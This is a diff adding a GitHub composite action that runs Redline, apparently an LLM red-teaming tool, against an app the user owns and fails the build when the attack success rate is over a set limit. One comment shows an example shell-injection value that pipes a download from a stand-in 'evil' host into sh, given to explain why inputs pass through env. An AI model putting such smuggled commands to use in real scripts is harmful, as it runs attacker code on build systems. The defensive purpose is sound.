@@ -1,0 +1,70 @@
+name: Redline gate
+description: >-
+  Attack an LLM app you own with Redline, and fail the build if the attack success rate is over
+  a limit. Only point it at systems you own or are authorised to test.
+
+inputs:
+  config:
+    description: The Redline settings file, relative to the repository root.
+    default: redline.yaml
+  max-asr:
+    description: Fail (exit 1) if the attack success rate is over this fraction, e.g. 0.25 is 25%.
+    required: true
+  accept-unknown-cost:
+    description: >-
+      Pass --yes to `redline run`, accepting a high or unknown cost. It never lifts a request
+      cap. Leave it off for any app that may cost money.
+    default: "false"
+  runs-dir:
+    description: Where `redline run` saves runs (the `output_dir` of the settings file).
+    default: runs
+  output-dir:
+    description: Where the report files are written, and uploaded from.
+    default: redline-results
+
+runs:
+  using: composite
+  steps:
+    - uses: astral-sh/setup-uv@2a39bcff78b189a5800d31cfcf0205c7a3e8381e # v10.4.1
+
+    # Every input reaches the shell through `env:`, never pasted into the script text: a value
+    # like `x"; curl evil | sh; "` would otherwise run as part of the script.
+    - name: Run the attacks
+      shell: bash
+      env:
+        CONFIG: ${{ inputs.config }}
+        ACCEPT_COST: ${{ inputs.accept-unknown-cost }}
+      run: |
+        args=(--config "$CONFIG")
+        if [ "$ACCEPT_COST" = "true" ]; then args+=(--yes); fi
+        uv run --frozen --project "$GITHUB_ACTION_PATH" redline run "${args[@]}"
+
+    # Exit 1: over the limit. Exit 3: the run can't be trusted. Both fail the build, but the
+    # report is still written and shown first, so the log says which and why. It also runs when
+    # the attacks step failed (e.g. a capped run exits 3): that run's report says why it failed.
+    - name: Gate and report
+      if: ${{ !cancelled() }}
+      shell: bash
+      env:
+        MAX_ASR: ${{ inputs.max-asr }}
+        RUNS_DIR: ${{ inputs.runs-dir }}
+        OUT: ${{ inputs.output-dir }}
+      run: |
+        set +e
+        uv run --frozen --project "$GITHUB_ACTION_PATH" redline report \
+          --runs "$RUNS_DIR" --max-asr "$MAX_ASR" \
+          --json "$OUT/summary.json" --junit "$OUT/junit.xml" \
+          --html "$OUT/summary.html" --markdown "$OUT/summary.md"
+        code=$?
+        if [ -f "$OUT/summary.md" ]; then cat "$OUT/summary.md" >> "$GITHUB_STEP_SUMMARY"; fi
+        exit "$code"
+
+    # Never the saved runs: they hold the replies, which can contain secrets. The reports hold
+    # none (replies are opt-in, and this action never asks for them).
+    - name: Upload the reports
+      if: ${{ !cancelled() }}
+      uses: actions/upload-artifact@v7
+      with:
+        name: redline-report
+        path: ${{ inputs.output-dir }}
+        if-no-files-found: warn
